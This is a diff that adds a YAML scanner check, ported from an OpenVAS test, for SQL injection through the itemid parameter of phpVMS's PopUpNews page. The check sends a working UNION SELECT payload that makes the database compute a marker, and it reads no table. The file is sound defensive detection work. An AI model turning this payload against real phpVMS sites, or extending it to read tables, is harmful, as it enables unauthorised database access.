@@ -1,0 +1,101 @@
+# phpVMS 2.1.934 / 2.1.935 PopUpNews 'itemid' SQL injection (no CVE)
+#
+# /index.php/PopUpNews/popupnewsitem/?itemid=<value> pastes itemid into a five-column query whose second
+# column is printed into the page.
+#
+# Detection (benign, read-only), in /phpvms, /php-vms and the web root, QoD 97:
+#   the landing page index.php must answer 200 with the phpVMS title, then
+#   itemid=123 UNION SELECT 1,concat(0x4e4f43544953,<a>*<b>),2,3,4-- -
+#   makes the database compute the product of two random 6-digit operands; the page must show NOCTIS<a×b>,
+#   which is not in the request, so a page that only echoes the URL cannot produce it. No table is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_phpvms_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement: computed marker instead of a fixed string.
+uid: a4795392-583a-482f-b16b-23b09a5d3a09
+name: "phpVMS PopUpNews itemid SQL injection"
+description: |
+  Tests phpVMS (virtual airline administration) for SQL injection through the itemid parameter of the PopUpNews
+  popupnewsitem page. In /phpvms, /php-vms and the web root, once the landing page identifies the product, the test
+  requests the page with an itemid value that appends a UNION query returning a marker with the product of two
+  random numbers computed by the database. The correct product in the page confirms that the database ran the
+  injected expression; the product is not part of the request, so a page that only echoes the URL is not
+  reported. No table is read and nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [phpvms, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/phpvms", "/php-vms", ""]
+      var: dir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: landing-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: landing
+
+  - id: inject-union
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php/PopUpNews/popupnewsitem/?itemid=123%20UNION%20SELECT%201,concat(0x4e4f43544953,{{m.a}}*{{m.b}}),2,3,4--%20-"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == "" && landing.status == 200 && type_of(landing.body) == "string" && landing.body.contains(">phpVMS<")'
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      if proof == "" && inj.status == 200 && type_of(inj.body) == "string" && egrep("NOCTIS" + prod + "([^0-9]|$)", inj.body) != "" { "UNION result NOCTIS" + prod } else { proof }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: 'NOCTIS'
+    on_match:
+      finding:
+        title: "phpVMS PopUpNews itemid SQL injection"
+        description: "The itemid parameter of the PopUpNews page made the database evaluate an injected expression and print its computed result in the page. The parameter is injectable."
+        remediation: "Upgrade phpVMS to a release that validates itemid, or remove the PopUpNews page."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/index.php/PopUpNews/popupnewsitem/, itemid parameter)"
+      stop: true
